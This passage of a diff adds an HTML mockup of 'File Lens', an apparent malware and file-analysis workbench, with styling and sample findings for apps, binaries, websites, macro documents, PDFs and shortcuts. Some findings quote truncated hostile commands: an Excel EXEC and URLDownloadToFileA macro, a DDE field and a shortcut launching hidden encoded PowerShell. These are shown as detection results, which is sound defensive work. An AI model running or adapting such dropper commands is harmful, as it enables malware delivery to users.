@@ -1,0 +1,572 @@
+<!doctype html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>File Lens — Workbench</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans+Condensed:wght@400;500;600;700&family=Instrument+Serif:ital@0;1&display=swap" rel="stylesheet">
+<style>
+/* ============================================================
+   FILE LENS — "Light-table" design system
+   Idea: an examiner's bench, not a SaaS dashboard.
+   - Paper/ink palette, one signal colour (amber), one alarm colour (oxide).
+   - Square corners, hairline rules, crop marks, catalogue numbers.
+   - Severity = a tick on the row's edge, never a coloured pill.
+   - Every fact carries its evidence number; one click pins it.
+   ============================================================ */
+:root{
+  --bg:#0e110f; --bg2:#131714; --bg3:#191e1a; --line:#29302a; --line2:#3a423b;
+  --ink:#ebe6d6; --dim:#a3a08e; --faint:#646859;
+  --amber:#f2a516; --amber-ink:#1a1405; --oxide:#e2633c; --verd:#74b9a5; --steel:#8fb0d8;
+  --grid:rgba(235,230,214,.028);
+  --serif:'Instrument Serif',Georgia,serif;
+  --mono:'IBM Plex Mono',ui-monospace,monospace;
+  --sans:'IBM Plex Sans Condensed','Arial Narrow',sans-serif;
+}
+:root[data-theme="light"]{
+  --bg:#efe9da; --bg2:#e7e0cd; --bg3:#ded6c0; --line:#cbc2a9; --line2:#b4aa8d;
+  --ink:#1c1e1a; --dim:#5c5948; --faint:#8b8670;
+  --amber:#9c6200; --amber-ink:#fff6e2; --oxide:#b0391a; --verd:#2c7261; --steel:#2f5f93;
+  --grid:rgba(28,30,26,.045);
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%}
+body{
+  background:var(--bg);color:var(--ink);font:14px/1.45 var(--sans);
+  background-image:linear-gradient(var(--grid) 1px,transparent 1px),linear-gradient(90deg,var(--grid) 1px,transparent 1px);
+  background-size:24px 24px;
+  display:grid;grid-template-rows:auto 1fr auto;grid-template-columns:232px 1fr 320px;
+  grid-template-areas:"case case case" "rail plate ledger" "cmd cmd cmd";overflow:hidden;
+}
+button{font:inherit;color:inherit;background:none;border:0;cursor:pointer}
+input,select,textarea{font:inherit;color:inherit}
+.mono{font-family:var(--mono);font-size:12px}
+.dim{color:var(--dim)} .faint{color:var(--faint)}
+.amber{color:var(--amber)} .oxide{color:var(--oxide)} .verd{color:var(--verd)}
+
+/* ---------- Case strip (top) ---------- */
+.case{grid-area:case;display:flex;align-items:stretch;border-bottom:1px solid var(--line2);background:var(--bg)}
+.brand{display:flex;align-items:center;gap:10px;padding:0 18px;border-right:1px solid var(--line);width:232px}
+.brand b{font:600 13px/1 var(--mono);letter-spacing:.32em}
+.lensmark{width:26px;height:26px}
+.specimen{flex:1;display:flex;align-items:center;gap:22px;padding:10px 18px;min-width:0}
+.specimen .name{font:400 26px/1 var(--serif);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.stamp{font:600 10.5px/1 var(--mono);letter-spacing:.18em;text-transform:uppercase;border:1px solid var(--amber);color:var(--amber);padding:5px 7px}
+.kv{display:flex;flex-direction:column;gap:3px;min-width:0}
+.kv span{font:500 10px/1 var(--mono);letter-spacing:.14em;text-transform:uppercase;color:var(--faint)}
+.kv em{font:400 12px/1 var(--mono);font-style:normal;white-space:nowrap}
+.case select{background:var(--bg2);border:1px solid var(--line);padding:6px 8px;font:12px var(--mono)}
+.modes{display:flex;border-left:1px solid var(--line)}
+.modes button{padding:0 16px;font:500 11px/1 var(--mono);letter-spacing:.14em;text-transform:uppercase;color:var(--dim);border-right:1px solid var(--line)}
+.modes button.on{color:var(--amber-ink);background:var(--amber)}
+.theme{padding:0 14px;color:var(--dim);font:11px var(--mono)}
+
+/* ---------- Rail (left) ---------- */
+.rail{grid-area:rail;border-right:1px solid var(--line);overflow:auto;padding:10px 0 30px;background:var(--bg)}
+.rail h6{font:600 10px/1 var(--mono);letter-spacing:.2em;color:var(--faint);text-transform:uppercase;padding:16px 18px 8px;display:flex;justify-content:space-between}
+.rail a{display:grid;grid-template-columns:30px 1fr auto;align-items:baseline;padding:5px 18px 5px 0;color:var(--dim);text-decoration:none;cursor:pointer;border-left:2px solid transparent}
+.rail a i{font:400 10px var(--mono);font-style:normal;color:var(--faint);text-align:right;padding-right:8px}
+.rail a:hover{color:var(--ink);background:var(--bg2)}
+.rail a.on{color:var(--ink);border-left-color:var(--amber);background:var(--bg2)}
+.rail a small{font:10px var(--mono);color:var(--faint)}
+.rail a small.h{color:var(--oxide)}
+
+/* ---------- Plate (centre) ---------- */
+.plate{grid-area:plate;overflow:auto;padding:26px 30px 60px;position:relative}
+.plate-head{display:flex;align-items:flex-end;justify-content:space-between;gap:20px;padding-bottom:14px;border-bottom:1px solid var(--line2);margin-bottom:22px}
+.plate-head h1{font:400 40px/1 var(--serif);letter-spacing:-.01em}
+.plate-head h1 em{color:var(--amber)}
+.plate-head .no{font:500 11px var(--mono);color:var(--faint);letter-spacing:.14em}
+.plate-head p{color:var(--dim);max-width:62ch;margin-top:8px}
+.acts{display:flex;gap:8px;flex-wrap:wrap}
+.btn{border:1px solid var(--line2);padding:7px 12px;font:500 11px/1 var(--mono);letter-spacing:.1em;text-transform:uppercase;color:var(--ink);background:var(--bg2)}
+.btn:hover{border-color:var(--amber);color:var(--amber)}
+.btn.go{background:var(--amber);color:var(--amber-ink);border-color:var(--amber)}
+.btn.warn{border-color:var(--oxide);color:var(--oxide)}
+
+/* crop-marked panel */
+.sheet{position:relative;border:1px solid var(--line);background:color-mix(in srgb,var(--bg2) 80%,transparent);padding:16px 18px;margin-bottom:18px}
+.sheet::before,.sheet::after{content:"";position:absolute;width:10px;height:10px;border:1px solid var(--amber)}
+.sheet::before{top:-5px;left:-5px;border-right:0;border-bottom:0}
+.sheet::after{bottom:-5px;right:-5px;border-left:0;border-top:0}
+.sheet h3{font:600 10.5px/1 var(--mono);letter-spacing:.2em;text-transform:uppercase;color:var(--dim);margin-bottom:12px;display:flex;justify-content:space-between}
+.cols{display:grid;gap:18px}
+.c2{grid-template-columns:1fr 1fr}.c3{grid-template-columns:repeat(3,1fr)}.c4{grid-template-columns:repeat(4,1fr)}
+.c21{grid-template-columns:2fr 1fr}.c12{grid-template-columns:1fr 2fr}
+
+/* facts */
+.facts{display:grid;grid-template-columns:auto 1fr;gap:6px 18px}
+.facts dt{font:500 10.5px/1.7 var(--mono);letter-spacing:.1em;text-transform:uppercase;color:var(--faint)}
+.facts dd{font:13px/1.5 var(--mono)}
+.big{font:400 44px/1 var(--serif)}
+.big small{font:12px var(--mono);color:var(--dim);margin-left:6px}
+
+/* ledger tables */
+table{width:100%;border-collapse:collapse}
+th{font:600 10px/1 var(--mono);letter-spacing:.16em;text-transform:uppercase;color:var(--faint);text-align:left;padding:8px 10px;border-bottom:1px solid var(--line2)}
+td{padding:8px 10px;border-bottom:1px solid var(--line);vertical-align:top}
+td.m{font:12px var(--mono)}
+tr.sev td:first-child{border-left:3px solid var(--line2)}
+tr.H td:first-child{border-left-color:var(--oxide)} tr.M td:first-child{border-left-color:var(--amber)}
+tr.L td:first-child{border-left-color:var(--steel)} tr.I td:first-child{border-left-color:var(--faint)}
+tr:hover td{background:var(--bg3)}
+.sevl{font:600 11px var(--mono)} .H .sevl{color:var(--oxide)} .M .sevl{color:var(--amber)} .L .sevl{color:var(--steel)} .I .sevl{color:var(--faint)}
+.pin{font:11px var(--mono);color:var(--faint);border:1px solid var(--line);padding:1px 5px;white-space:nowrap}
+.pin:hover{color:var(--amber);border-color:var(--amber)}
+.ev{font:11px var(--mono);color:var(--faint)}
+
+/* analog gauge strip */
+.gauge{position:relative;height:38px;margin:8px 0 4px;border-bottom:1px solid var(--line2);
+  background:repeating-linear-gradient(90deg,var(--line2) 0 1px,transparent 1px 10%) bottom/100% 10px no-repeat,
+             repeating-linear-gradient(90deg,var(--line) 0 1px,transparent 1px 2%) bottom/100% 5px no-repeat}
+.gauge .needle{position:absolute;bottom:0;width:2px;height:34px;background:var(--oxide)}
+.gauge .needle::after{content:attr(data-v);position:absolute;top:-2px;left:6px;font:600 12px var(--mono);color:var(--oxide)}
+.gscale{display:flex;justify-content:space-between;font:10px var(--mono);color:var(--faint)}
+
+/* tick bars */
+.bar{height:8px;background:repeating-linear-gradient(90deg,var(--line) 0 3px,transparent 3px 5px)}
+.bar b{display:block;height:100%;background:repeating-linear-gradient(90deg,var(--amber) 0 3px,transparent 3px 5px)}
+
+/* code */
+pre.code{font:12px/1.65 var(--mono);background:var(--bg);border:1px solid var(--line);padding:12px 14px;overflow:auto;max-height:420px;color:var(--dim)}
+pre.code .k{color:var(--amber)} pre.code .s{color:var(--verd)} pre.code .c{color:var(--faint)} pre.code .x{color:var(--oxide)} pre.code .a{color:var(--steel)}
+.split{display:grid;grid-template-columns:230px 1fr 260px;border:1px solid var(--line);min-height:460px}
+.split>div{border-right:1px solid var(--line);overflow:auto;max-height:520px}
+.split>div:last-child{border-right:0}
+.list a{display:flex;justify-content:space-between;padding:5px 10px;font:12px var(--mono);color:var(--dim);cursor:pointer;border-bottom:1px solid var(--line)}
+.list a.on,.list a:hover{color:var(--ink);background:var(--bg3)}
+.tree{font:12px/1.8 var(--mono);padding:10px;color:var(--dim)}
+.tree b{color:var(--ink);font-weight:500}
+
+/* intake */
+.intake{display:grid;grid-template-columns:1.3fr 1fr;gap:18px}
+.drop{border:1px dashed var(--line2);min-height:250px;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:14px;text-align:center;padding:30px;position:relative}
+.drop .big{font-size:56px}
+.reticle{position:absolute;inset:16px;pointer-events:none}
+.reticle::before,.reticle::after{content:"";position:absolute;background:var(--line)}
+.reticle::before{left:50%;top:0;bottom:0;width:1px}.reticle::after{top:50%;left:0;right:0;height:1px}
+.drop>*{position:relative;background:var(--bg2);padding:2px 10px}
+.field{display:flex;border:1px solid var(--line2)}
+.field span{padding:10px 12px;font:12px var(--mono);color:var(--faint);border-right:1px solid var(--line)}
+.field input{flex:1;background:transparent;border:0;padding:10px 12px;font:13px var(--mono);outline:none}
+.recent td{font-size:13px}
+
+/* filmstrip / phone */
+.film{display:flex;gap:12px;overflow:auto;padding-bottom:6px}
+.frame{flex:0 0 120px;border:1px solid var(--line2);background:var(--bg)}
+.frame .scr{height:210px;margin:8px;border:1px solid var(--line);background:
+  linear-gradient(var(--bg3),var(--bg3)) 10px 14px/60% 10px no-repeat,
+  linear-gradient(var(--line),var(--line)) 10px 34px/80% 6px no-repeat,
+  linear-gradient(var(--line),var(--line)) 10px 46px/70% 6px no-repeat,
+  linear-gradient(var(--line),var(--line)) 10px 58px/75% 6px no-repeat,
+  linear-gradient(var(--line2),var(--line2)) 10px 80px/calc(100% - 20px) 60px no-repeat,
+  linear-gradient(var(--amber),var(--amber)) 10px 170px/45% 16px no-repeat}
+.frame p{font:10.5px var(--mono);padding:0 8px 8px;color:var(--dim)}
+.lanes{border:1px solid var(--line)}
+.lane{display:grid;grid-template-columns:120px 1fr;border-bottom:1px solid var(--line);min-height:34px}
+.lane:last-child{border-bottom:0}
+.lane>span{font:600 10px/34px var(--mono);letter-spacing:.14em;text-transform:uppercase;color:var(--faint);padding-left:10px;border-right:1px solid var(--line)}
+.lane>div{position:relative}
+.lane i{position:absolute;top:9px;width:6px;height:16px;background:var(--amber)}
+.lane i.o{background:var(--oxide)} .lane i.v{background:var(--verd)} .lane i.s{background:var(--steel)}
+.gate{border:1px solid var(--oxide);padding:14px 16px;display:flex;gap:16px;align-items:center;margin-bottom:18px}
+.gate b{color:var(--oxide);font:600 11px var(--mono);letter-spacing:.16em}
+.gate label{display:flex;gap:8px;align-items:center;color:var(--dim)}
+
+/* diff */
+.diff td.m:first-child{width:22px;text-align:center;font-weight:600}
+tr.add td{background:color-mix(in srgb,var(--verd) 8%,transparent)} tr.add td:first-child{color:var(--verd)}
+tr.rem td{background:color-mix(in srgb,var(--oxide) 8%,transparent)} tr.rem td:first-child{color:var(--oxide)}
+tr.chg td:first-child{color:var(--amber)}
+
+/* builder */
+.log{font:12px/1.7 var(--mono);background:var(--bg);border:1px solid var(--line);padding:10px 12px;height:300px;overflow:auto;color:var(--dim)}
+.log b{color:var(--amber);font-weight:500}
+.pair{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+.shot{aspect-ratio:16/10;border:1px solid var(--line2);background:
+  linear-gradient(var(--bg3),var(--bg3)) 0 0/100% 14% no-repeat,
+  linear-gradient(var(--line2),var(--line2)) 8% 30%/40% 8% no-repeat,
+  linear-gradient(var(--line),var(--line)) 8% 46%/70% 4% no-repeat,
+  linear-gradient(var(--line),var(--line)) 8% 54%/62% 4% no-repeat,
+  linear-gradient(var(--amber),var(--amber)) 8% 70%/18% 9% no-repeat,var(--bg)}
+.shot.b{filter:saturate(.6) hue-rotate(-12deg)}
+.cap{font:10.5px var(--mono);color:var(--faint);margin-top:4px;display:flex;justify-content:space-between}
+
+/* index */
+.idx{columns:3 260px;column-gap:24px}
+.idx section{break-inside:avoid;margin-bottom:18px}
+.idx h4{font:400 22px/1.2 var(--serif);border-bottom:1px solid var(--line2);padding-bottom:4px;margin-bottom:6px}
+.idx a{display:flex;justify-content:space-between;gap:10px;font-size:13px;color:var(--dim);padding:2px 0;cursor:pointer}
+.idx a:hover{color:var(--amber)}
+.idx a span{font:10px var(--mono);color:var(--faint);white-space:nowrap}
+.tag{font:600 9.5px var(--mono);letter-spacing:.12em;padding:2px 5px;border:1px solid var(--line2);color:var(--faint);text-transform:uppercase}
+.tag.plan{border-style:dashed}
+
+/* ---------- Ledger (right) ---------- */
+.ledger{grid-area:ledger;border-left:1px solid var(--line);display:flex;flex-direction:column;background:var(--bg);min-height:0}
+.ltabs{display:flex;border-bottom:1px solid var(--line)}
+.ltabs button{flex:1;padding:12px 0;font:600 10.5px var(--mono);letter-spacing:.16em;text-transform:uppercase;color:var(--faint);border-right:1px solid var(--line)}
+.ltabs button:last-child{border-right:0}
+.ltabs button.on{color:var(--ink);box-shadow:inset 0 -2px var(--amber)}
+.lbody{flex:1;overflow:auto;padding:12px 14px}
+.entry{border-bottom:1px solid var(--line);padding:9px 0}
+.entry .ev{display:flex;justify-content:space-between}
+.entry p{font-size:13px;margin-top:3px}
+.note{border-left:2px solid var(--amber);padding:6px 10px;margin:10px 0;background:var(--bg2);font-size:13px}
+.note.q{border-left-color:var(--steel)}
+.note small{display:block;font:10px var(--mono);color:var(--faint);margin-bottom:3px}
+.lfoot{border-top:1px solid var(--line);padding:10px 14px;display:flex;gap:8px}
+
+/* ---------- Command line (bottom) ---------- */
+.cmd{grid-area:cmd;display:flex;align-items:center;border-top:1px solid var(--line2);background:var(--bg);height:40px}
+.cmd .p{font:600 12px var(--mono);color:var(--amber);padding:0 12px 0 18px}
+.cmd input{flex:1;background:transparent;border:0;outline:none;font:13px var(--mono)}
+.cmd .st{display:flex;height:100%}
+.cmd .st span{font:11px var(--mono);color:var(--faint);padding:0 14px;border-left:1px solid var(--line);display:flex;align-items:center;gap:6px}
+.dot{width:6px;height:6px;background:var(--verd);display:inline-block}
+.dot.off{background:var(--faint)}
+.palette{position:fixed;left:50%;bottom:52px;transform:translateX(-50%);width:min(640px,90vw);border:1px solid var(--amber);background:var(--bg);display:none;z-index:9}
+.palette.open{display:block}
+.palette a{display:grid;grid-template-columns:200px 1fr;padding:7px 14px;font:12px var(--mono);color:var(--dim);cursor:pointer;border-bottom:1px solid var(--line)}
+.palette a:hover,.palette a.sel{background:var(--bg2);color:var(--ink)}
+.palette a b{color:var(--amber);font-weight:500}
+
+*{scrollbar-width:thin;scrollbar-color:var(--line2) transparent}
+::-webkit-scrollbar{width:8px;height:8px}::-webkit-scrollbar-thumb{background:var(--line2)}::-webkit-scrollbar-track{background:transparent}
+@media (max-width:1180px){body{grid-template-columns:200px 1fr;grid-template-areas:"case case" "rail plate" "cmd cmd"}.ledger{display:none}.brand{width:200px}}
+@media (max-width:760px){body{grid-template-columns:1fr;grid-template-areas:"case" "plate" "cmd"}.rail{display:none}.specimen .kv{display:none}.c2,.c3,.c4,.c21,.c12,.intake,.split{grid-template-columns:1fr}}
+</style>
+</head>
+<body>
+
+<header class="case">
+  <div class="brand">
+    <svg class="lensmark" viewBox="0 0 26 26" fill="none" stroke="currentColor"><circle cx="13" cy="13" r="10"/><circle cx="13" cy="13" r="4" stroke="var(--amber)"/><path d="M13 1v5M13 20v5M1 13h5M20 13h5"/></svg>
+    <b>FILE&nbsp;LENS</b>
+  </div>
+  <div class="specimen">
+    <select id="targetSel" title="Open cases"></select>
+    <div class="name" id="tName"></div>
+    <div class="stamp" id="tKind"></div>
+    <div class="kv"><span>SHA-256</span><em id="tSha"></em></div>
+    <div class="kv"><span>Evidence</span><em id="tEv"></em></div>
+    <div class="kv"><span>Opened</span><em>01 Dec 2026 14:22</em></div>
+  </div>
+  <div class="modes" id="modes">
+    <button data-mode="static" class="on" title="Reads bytes only. Nothing runs.">Static</button>
+    <button data-mode="live" title="Runs or visits the target. Always asks first.">Live</button>
+    <button data-mode="build" title="Brief, builder and check.">Build</button>
+    <button class="theme" id="themeBtn" title="Darkroom / Daylight">◐ Daylight</button>
+  </div>
+</header>
+
+<nav class="rail" id="rail"></nav>
+<main class="plate" id="plate"></main>
+
+<aside class="ledger">
+  <div class="ltabs"><button class="on" data-l="ev">Evidence</button><button data-l="nb">Notebook</button><button data-l="act">Activity</button></div>
+  <div class="lbody" id="lbody"></div>
+  <div class="lfoot"><button class="btn">Export report</button><button class="btn">JSON</button><button class="btn">HTML snapshot</button></div>
+</aside>
+
+<footer class="cmd">
+  <span class="p">filelens ›</span>
+  <input id="cmdIn" placeholder="type a command or press /  —  e.g. uses SmsManager · compare · phone-run --trace · decompile 0x401a20">
+  <div class="st">
+    <span><i class="dot"></i>rizin</span><span><i class="dot"></i>Ghidra</span><span><i class="dot"></i>JADX</span><span><i class="dot off"></i>Frida</span><span><i class="dot"></i>Galaxy S10</span><span>MCP :stdio</span>
+  </div>
+</footer>
+<div class="palette" id="palette"></div>
+
+<script>
+/* ===================== DATA ===================== */
+const TARGETS = {
+  apk:{name:'Cantina 6.40.0.apk',kind:'Android app · APK',sha:'9f2c41e0…7ab3',ev:214,
+       lenses:['overview','manifest','permissions','components','resources','files','dex','native','certs','nettrust','security','size','brief']},
+  exe:{name:'putty.exe',kind:'Windows program · PE32+',sha:'1d0c8b77…e410',ev:162,
+       lenses:['p-overview','signature','protections','sections','imports','interface','strings','code','brief']},
+  elf:{name:'/usr/bin/gh',kind:'Linux program · ELF x86-64 · Go',sha:'44be09aa…12c8',ev:131,
+       lenses:['p-overview','protections','sections','imports','strings','code','sandbox','brief']},
+  web:{name:'https://example-shop.com',kind:'Website · 14 pages',sha:'capture 7c1e…',ev:96,
+       lenses:['w-pages','w-requests','w-scripts','w-cookies','w-headers','w-forms','brief']},
+  doc:{name:'Invoice_0412.docm',kind:'Word document · macros',sha:'b81f00d2…3a19',ev:38,
+       lenses:['o-macros','o-xlm','o-dde','o-embedded']},
+  pdf:{name:'receipt-2026.pdf',kind:'PDF 1.7',sha:'5e66a2c9…0bb1',ev:12,lenses:['pdf-actions','pdf-attach','pdf-objects']},
+  jar:{name:'jadx-1.5.1-all.jar',kind:'Java archive · 34,605 classes',sha:'c3a9f1b0…99d2',ev:58,lenses:['j-classes','j-findings']},
+  net:{name:'Newtonsoft.Json.dll',kind:'.NET assembly',sha:'02bd7741…aa50',ev:44,lenses:['n-types','n-pinvoke','n-findings','p-overview','signature']},
+  ele:{name:'Slack/resources/app.asar',kind:'Electron app · 33.2',sha:'6fd3e012…8c41',ev:71,lenses:['e-fuses','e-prefs','e-ipc','e-secrets']},
+  wasm:{name:'engine.wasm',kind:'WebAssembly · Rust',sha:'aa01c3f4…7710',ev:19,lenses:['wa-imports','wa-producers']},
+  lnk:{name:'Resume.pdf.lnk',kind:'Windows shortcut',sha:'d40e19bc…ff02',ev:9,lenses:['lnk']},
+};
+const ICON = {apk:'A',exe:'W',elf:'L',web:'⌁',doc:'D',pdf:'P',jar:'J',net:'N',ele:'E',wasm:'≋',lnk:'↗'};
+
+/* generic plates: [title, intro, columns, rows] — rows starting with H/M/L/I get a severity tick */
+const P = {
+  manifest:['Manifest','Decoded AndroidManifest.xml — package, SDK levels, startup class, launcher.',['Field','Value','Evidence'],[['package','com.cantina.app','E-1A04'],['versionName / code','6.40.0 / 6400','E-1A05'],['minSdk → targetSdk','26 → 35','E-1A06'],['Application class','com.cantina.App','E-1A07'],['Launcher activity','.ui.SplashActivity','E-1A08'],['extractNativeLibs','false','E-1A09'],['usesCleartextTraffic','false','E-1A0A']]],
+  permissions:['Permissions','Grouped by Android protection level. Dangerous ones first.',['','Permission','Tier','What it allows'],[['H','READ_CONTACTS','dangerous','Read every contact on the phone'],['H','ACCESS_FINE_LOCATION','dangerous','Precise GPS location'],['M','CAMERA','dangerous','Take pictures and video'],['M','RECORD_AUDIO','dangerous','Use the microphone'],['L','POST_NOTIFICATIONS','dangerous','Show notifications'],['I','INTERNET','normal','Open network connections'],['I','BILLING','signature','Google Play purchases']]],
+  components:['Components','Activities, services, receivers and providers — exported ones that need no permission are flagged.',['','Component','Kind','Exported','Guard'],[['H','.share.ShareReceiver','receiver','yes','none'],['M','.deeplink.LinkActivity','activity','yes','intent filter · cantina://'],['I','.push.FcmService','service','yes','SDK: Firebase'],['I','.data.FileProvider','provider','no','—']]],
+  resources:['Resources','resources.arsc decoded — strings, colours, values and layouts by type.',['Type','Key','Value'],[['string','app_name','Cantina'],['string','onboarding_title','Find your people'],['color','brand_primary','#FF5A3C'],['bool','enable_beta_feed','true'],['layout','activity_main','res/layout/activity_main.xml']]],
+  files:['Files','Every entry in the archive with category, sizes and inline preview (images, video, HTML, text).',['Path','Category','Size','Packed'],[['classes.dex','code','11.8 MB','4.1 MB'],['classes2.dex','code','9.2 MB','3.3 MB'],['lib/arm64-v8a/libsqlcipher.so','native','4.4 MB','1.9 MB'],['res/raw/intro.mp4','media','2.1 MB','2.1 MB'],['assets/terms.html','web','48 KB','12 KB']]],
+  native:['Native libraries','.so files by ABI — symbols, risky imports, strings.',['','Library','ABI','Notes'],[['M','libguard.so','arm64-v8a','imports ptrace, mprotect · stripped'],['I','libsqlcipher.so','arm64-v8a','SQLCipher (encrypted SQLite)'],['I','libc++_shared.so','arm64-v8a','C++ runtime']]],
+  certs:['Signing certificates','PKCS#7 parsed: signer, validity, algorithm, scheme.',['Field','Value'],[['Signer','CN=Cantina Inc., O=Cantina, C=US'],['Valid','2019-03-02 → 2049-02-24'],['Algorithm','SHA256withRSA (2048)'],['Serial','5c:9a:1e:…:0f'],['Schemes','v2 + v3'],['Known test key?','no']]],
+  nettrust:['Network trust','network_security_config.xml with the manifest cleartext flag.',['','Rule','Detail'],[['M','Cleartext allowed','*.cdn-legacy.cantina.net'],['I','Pins','api.cantina.com · 2 SHA-256 pins · expire 2027-06'],['L','User CAs trusted','debug-overrides only']]],
+  size:['Size report','Where the bytes go — by folder and by category.',['Part','Size','Share'],[['classes*.dex','21.0 MB','44%'],['lib/','12.6 MB','26%'],['res/','8.9 MB','19%'],['assets/','4.0 MB','8%'],['other','1.4 MB','3%']]],
+  signature:['Signature','Authenticode: file hash recomputed, signer verified. Chain to a trusted root and revocation are not checked yet — and the screen says so.',['Check','Result'],[['File unchanged since signing','✔ yes'],['Signer signature verifies','✔ yes (RSA)'],['Signer','Simon Tatham'],['Issuer','Sectigo Public Code Signing CA R36'],['Timestamp','RFC 3161 · 2025-04-12'],['Chain to trusted root','— not checked yet'],['Revocation','— not checked yet']]],
+  protections:['Protections','Exploit mitigations read from the headers.',['','Protection','State'],[['I','ASLR / high-entropy','on / on'],['I','DEP / NX','on'],['L','Control Flow Guard','off'],['I','RELRO (ELF)','full'],['I','Stack canary · FORTIFY','yes · yes']]],
+  sections:['Sections','With entropy (packed or encrypted data shows near 8.0) and access rights.',['','Section','Size','Entropy','Access'],[['I','.text','612 KB','6.41','r-x'],['I','.rdata','288 KB','5.10','r--'],['M','.vmp0','1.2 MB','7.96','rwx'],['I','.rsrc','96 KB','4.2','r--']]],
+  imports:['Imports & exports','Grouped by library; calls that suggest abilities are marked.',['','Library','Function','Ability'],[['M','kernel32.dll','CreateRemoteThread','write into other programs'],['L','ws2_32.dll','connect','network'],['I','advapi32.dll','RegOpenKeyExW','registry'],['I','user32.dll','GetKeyboardState','normal input (narrowed)']]],
+  interface:['Interface text','Menus, dialog boxes and string tables from resources — the raw material for a Build Brief.',['Kind','Item','Detail'],[['menu','Session ▸ Save','Ctrl+S'],['dialog','PuTTY Configuration','42 controls'],['dialog','About PuTTY','4 controls'],['strings','table 7','248 strings']]],
+  strings:['Strings & indicators','Addresses, domains, IPs, registry keys, paths, e-mails — and secrets.',['','Kind','Value','Where'],[['H','secret','AKIA••••••••••••Q7RX','.rdata +0x1a2f0'],['M','url','http://update.example.net/check','.rdata'],['I','domain','the.earth.li','.rdata'],['I','registry','HKCU\\Software\\SimonTatham','.rdata']]],
+  'w-requests':['Requests','Every request the pages made, grouped by host.',['','Host','Requests','Kind'],[['I','example-shop.com','212','first party'],['M','cdn.tracker-x.io','38','tracker · session replay'],['I','fonts.gstatic.com','9','fonts'],['L','api.payments.io','4','third party']]],
+  'w-scripts':['Scripts & secrets','Each script downloaded through the same session and scanned; source maps checked for public source.',['','Script','Finding'],[['H','/static/app.4f1c.js','Stripe secret key literal'],['M','/static/app.4f1c.js.map','public source map with full source'],['I','gtag.js','analytics']]],
+  'w-cookies':['Cookies & trackers','',['','Cookie','Host','Flags'],[['M','sid','example-shop.com','no HttpOnly'],['L','_ga','.example-shop.com','third-party analytics'],['M','rr_session','tracker-x.io','session replay']]],
+  'w-headers':['Security headers','',['','Header','State'],[['M','Content-Security-Policy','missing'],['L','Strict-Transport-Security','missing'],['I','X-Content-Type-Options','nosniff'],['L','Server','nginx/1.18.0 (version shown)']]],
+  'w-forms':['Forms','',['','Form','Page','Posts to'],[['H','newsletter','/','http:// (not encrypted)'],['M','contact','/contact','off-site · formspree.io'],['I','sign-in','/account','same site · not submitted']]],
+  'o-xlm':['Excel 4 macros','Macro sheets decoded, Auto_Open found.',['','Cell','Formula'],[['H','R1C1','=EXEC("cmd /c …")'],['M','R2C1','=CALL("urlmon","URLDownloadToFileA",…)'],['I','Auto_Open','→ Macro1!R1C1']]],
+  'o-dde':['DDE & links','',['','Kind','Target'],[['H','DDE field','cmd /c powershell -enc …'],['M','Remote template','https://files.example.net/t.dotm'],['L','Linked OLE object','\\\\share\\obj.bin']]],
+  'o-embedded':['Embedded objects','',['','Object','Original name','Notes'],[['H','Package','invoice.exe','embedded program'],['M','Package','readme.lnk','shortcut → powershell'],['L','Equation.3','—','Equation Editor']]],
+  'pdf-actions':['Scripts & actions','',['','Kind','Detail'],[['M','OpenAction','runs JavaScript on open'],['H','Launch','cmd.exe /c start …'],['I','URI links','3']]],
+  'pdf-attach':['Attachments','',['','File','Size'],[['H','update.js','4 KB'],['I','terms.txt','2 KB']]],
+  'pdf-objects':['Objects','Compressed and object streams opened; escaped names decoded.',['Object','Type','Notes'],[['12 0 R','JavaScript','in object stream'],['31 0 R','EmbeddedFile','update.js'],['40 0 R','XFA','form']]],
+  'j-classes':['Classes','Every class with superclass and methods; decompile to Java with Vineflower.',['Class','Super','Methods'],[['jadx.cli.JadxCLI','Object','6'],['jadx.core.dex.nodes.ClassNode','NotificationAttrNode','118'],['jadx.api.JadxDecompiler','Object','64']]],
+  'j-findings':['Findings','Each names the calling class.',['','Finding','Caller'],[['M','Runtime.exec','jadx.gui.utils.SystemInfo'],['L','Reflection','jadx.core.plugins…'],['I','Network','jadx.gui.update.JadxUpdate']]],
+  'n-types':['Types','All 493 types; decompile any to C# with ILSpy.',['Type','Kind','Members'],[['Newtonsoft.Json.JsonConvert','class','84'],['Newtonsoft.Json.Linq.JObject','class','61'],['Newtonsoft.Json.Formatting','enum','2']]],
+  'n-pinvoke':['Native calls (P/Invoke)','',['','DLL','Function'],[['I','kernel32','GetCurrentThreadId']]],
+  'n-findings':['.NET findings','',['','Finding','Where'],[['L','Run-time code generation','Serialization.DynamicReflectionDelegateFactory'],['I','Reflection','many']]],
+  'e-fuses':['Fuses & versions','Read from the Electron binary.',['','Fuse','State'],[['I','Electron / Chromium','33.2 / 130'],['M','RunAsNode','on'],['L','OnlyLoadAppFromAsar','off'],['I','EnableCookieEncryption','on']]],
+  'e-prefs':['Window settings','',['','Window','Setting'],[['H','updater.html','nodeIntegration: true'],['M','main','sandbox: false'],['I','main','contextIsolation: true']]],
+  'e-ipc':['IPC channels','',['','Channel','Handler'],[['M','run-command','main/ipc.js:212'],['I','get-settings','main/ipc.js:40']]],
+  'e-secrets':['Secrets & source maps','Test placeholders reported separately.',['','Kind','Where'],[['M','API key','dist/main.js'],['I','placeholder key','test/fixtures.js']]],
+  'wa-imports':['Imports & exports','Checked against the engine\u2019s own WebAssembly.Module.',['','Name','Kind'],[['I','env.memory','memory'],['M','wasi_snapshot_preview1.sock_open','function'],['I','run','export']]],
+  'wa-producers':['Producers & data','',['Field','Value'],[['Language','Rust'],['Compiler','rustc 1.82'],['Source map','none'],['Miner signs','none']]],
+  lnk:['Shortcut','What it really runs.',['','Field','Value'],[['H','Target','C:\\Windows\\System32\\cmd.exe'],['H','Arguments','/c powershell -w hidden -enc JAB…  (space-padded)'],['M','Icon','shell32.dll,-152 (document icon on a program)'],['I','Made on','DESKTOP-7Q1 · MAC 00:0c:29:…']]],
+};
